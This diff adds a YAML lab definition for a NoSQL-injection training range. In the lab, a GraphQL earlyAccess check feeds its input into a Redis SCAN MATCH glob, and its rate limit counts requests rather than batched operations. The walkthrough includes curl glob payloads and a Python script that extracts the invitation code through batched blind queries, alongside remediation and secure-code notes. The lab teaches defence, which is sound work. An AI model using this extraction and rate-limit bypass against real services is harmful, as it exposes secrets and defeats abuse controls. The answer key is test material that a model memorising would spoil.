@@ -1,0 +1,120 @@
+# GQL-08: Early access, one batch. Lab data for the NoSQLi Range academy.
+id: GQL-08
+order: 47
+title: Early access, one batch
+category: graphql-api
+technique: blind
+api: graphql
+api_entry: http://127.0.0.1:8680/graphql (introspection on; the mobile app uses /graphql/app)
+difficulty: Advanced
+engine: redis
+engine_version: Redis 8.2.11
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-799
+summary: earlyAccess(code) puts the code into a Redis SCAN MATCH glob, so A* asks whether the code starts with A. Aliases are refused,
+  but /graphql takes a batch of operations, and the allowance counts HTTP requests.
+scenario: 'The Lapis 14 Ultrabook launch opens early to holders of an invitation code: six characters from ABCDEFGHJKLMNPQRSTUVWXYZ23456789.
+  earlyAccess(code) answers true or false, once per operation and 12 times a minute.'
+objective: Recover the early-access invitation code and have the check confirm it.
+application:
+  feature: 'Marketplace API: Query.earlyAccess (batched operations)'
+  route: POST /graphql with a JSON array of operations
+  vulnerable_parameter: code (String)
+  other_parameters:
+  - 'the batch: an array of operations'
+  query_context: SCAN … MATCH nm2:<lab>:ea:<code> over the lab's Redis keys; only true or false comes back
+  start: /marketplace
+query:
+  vulnerable: SCAN 0 MATCH nm2:gql08:ea:K* COUNT 1000   // x32 operations, one request
+  secure: 'EXISTS nm2:gql08:ea:K7QM2X   // code: six letters or digits; each operation counts'
+learning_objectives:
+- Send batched GraphQL operations (an array in one request).
+- Extract a secret one yes/no answer at a time through a glob.
+prerequisites:
+- REST-06 and GQL-03 help.
+- Python 3 with requests for the extraction script.
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: these queries need no account'
+completion:
+  rule: target_documents_returned
+  condition: The early-access check confirmed the exact invitation code.
+  evidence: The shop reports the invitation's id only when the exact code was sent; the validator compares it with the launch invitation.
+reset:
+  procedure: Deletes and reseeds this lab's Redis namespace with a new random invitation code and new ACL passwords, and rebuilds nm2_lab_gql08.
+    Your progress is kept.
+  scope:
+  - mongodb
+  - redis
+secure_implementation:
+  reference: services/shop/src/features/graphql.js (region NM2:GQL-08 secure, earlyAccess)
+  summary: The code must be six letters or digits and is read by its exact key name (EXISTS); every operation in a batch counts against
+    the allowance.
+code:
+  region: NM2:GQL-08
+  vulnerable: services/shop/src/vulnerable/gql08-early-access.js
+  secure: services/shop/src/features/graphql.js
+source_to_sink:
+- 'Source: the code argument of earlyAccess, in each operation of a batch.'
+- 'Sink: SCAN … MATCH <prefix>:ea:<code>.'
+- 'Observed: true or false.'
+root_cause: The code is used as a glob pattern, and the allowance counts requests while one request can carry many operations.
+remediation:
+- Read keys by exact name; never build patterns from input.
+- Count each operation (and each field) of a batch against limits, or refuse batches.
+hints:
+- Try a code with * in it.
+- Aliases are refused. The Developers page says /graphql takes an array of operations.
+- One batch of 32 operations tests every character for one position.
+solution:
+  walkthrough:
+  - text: 'Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser''s developer tools into a shell variable:'
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'A glob instead of a code (true: some code matches):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      {"query": "query($c: String!) { earlyAccess(code: $c) }", "variables": {"c": "*"}}
+      JSON
+  - text: 'Aliases are refused ("earlyAccess may be asked once per operation."); a batch is not:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' \
+        --data-binary @- http://127.0.0.1:8680/graphql <<'JSON'
+      [
+       {
+        "query": "query($c: String!) { earlyAccess(code: $c) }",
+        "variables": {
+         "c": "A*"
+        }
+       },
+       {
+        "query": "query($c: String!) { earlyAccess(code: $c) }",
+        "variables": {
+         "c": "B*"
+        }
+       }
+      ]
+      JSON
+  - text: 'Test every character for each position in one batch, then confirm:'
+    code: |-
+      import requests
+      URL = "http://127.0.0.1:8680/graphql"
+      H = {"Cookie": "<paste $C>"}
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")
+      Q = "query($c: String!) { earlyAccess(code: $c) }"
+
+      def batch(codes):  # one request: one operation per code
+          out = requests.post(URL, headers=H, json=[{"query": Q, "variables": {"c": c}} for c in codes]).json()
+          return [o["data"]["earlyAccess"] for o in out]
+
+      code = ""
+      for _ in range(6):
+          code += [c for c, ok in zip(A, batch([code + c + "*" for c in A])) if ok][0]
+      print(code, batch([code]))
+  - text: The last check confirms the code and the lab is solved. In the secure build * is not a code (false), and each operation counts
+      against the 12 a minute.
+database_notes: In a SCAN MATCH pattern * ? and [..] are wildcards. Six batches of 32 operations recover the code.
+regression_test: tests/e2e/test_labs.py::test_exploit[GQL-08-vulnerable]
